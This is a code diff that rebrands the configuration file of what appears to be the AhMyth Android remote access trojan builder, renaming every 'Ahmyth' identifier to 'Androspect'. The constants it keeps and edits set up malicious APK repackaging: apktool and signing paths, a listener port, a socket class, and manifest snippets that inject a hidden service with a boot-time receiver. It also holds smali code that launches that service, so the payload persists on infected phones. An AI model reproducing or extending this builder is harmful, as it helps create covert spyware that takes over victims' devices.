@@ -2,27 +2,27 @@ var path = require("path");
 
 
 //---------------------App Controller Vars----------------------------------
-exports.apkName = 'Ahmyth.apk';
-exports.signedApkName = 'Ahmyth.s.apk';
-exports.ahmythApkFolderPath = path.join(__dirname, '..', '..', 'Factory/Ahmyth').replace("app.asar", "app.asar.unpacked");
+exports.apkName = 'Androspect.apk';
+exports.signedApkName = 'Androspect.s.apk';
+exports.AndrospectApkFolderPath = path.join(__dirname, '..', '..', 'Factory/Androspect').replace("app.asar", "app.asar.unpacked");
 exports.apktoolJar = path.join(__dirname, '..', '..', 'Factory/apktool.jar').replace("app.asar", "app.asar.unpacked");
 exports.signApkJar = path.join(__dirname, '..', '..', 'Factory/sign.jar').replace("app.asar", "app.asar.unpacked");;
-exports.dataDir = 'AhMyth'
+exports.dataDir = 'Androspect'
 exports.downloadPath = 'Downloads';
 exports.outputApkPath = 'Output';
 exports.logColors = { RED: "red", GREEN: "green", DEFAULT: "white" };
 exports.logStatus = { SUCCESS: 1, FAIL: 0 };
 exports.defaultPort = 42474;
-exports.IOSocketPath = 'smali/ahmyth/mine/king/ahmyth/IOSocket.smali';
-exports.ahmythService = '<service android:enabled="true" android:exported="false" android:name="ahmyth.mine.king.ahmyth.MainService"/>';
-exports.ahmythReciver = '<receiver android:enabled="true" android:exported="true" android:name="ahmyth.mine.king.ahmyth.MyReceiver">' +
+exports.IOSocketPath = 'smali/androspect/mine/king/androspect/IOSocket.smali';
+exports.AndrospectService = '<service android:enabled="true" android:exported="false" android:name="androspect.mine.king.androspect.MainService"/>';
+exports.AndrospectReciver = '<receiver android:enabled="true" android:exported="true" android:name="androspect.mine.king.androspect.MyReceiver">' +
     '<intent-filter>' +
     '<action android:name="android.intent.action.BOOT_COMPLETED"/>' +
     '</intent-filter>' +
     '</receiver>';
 exports.serviceSrc = '\n\n    new-instance v0, Landroid/content/Intent;' +
     '\n\n' +
-    '    const-class v1, Lahmyth/mine/king/ahmyth/MainService;' +
+    '    const-class v1, Landrospect/mine/king/androspect/MainService;' +
     '\n\n' +
     '    invoke-direct {v0, p0, v1}, Landroid/content/Intent;-><init>(Landroid/content/Context;Ljava/lang/Class;)V' +
     '\n\n' +
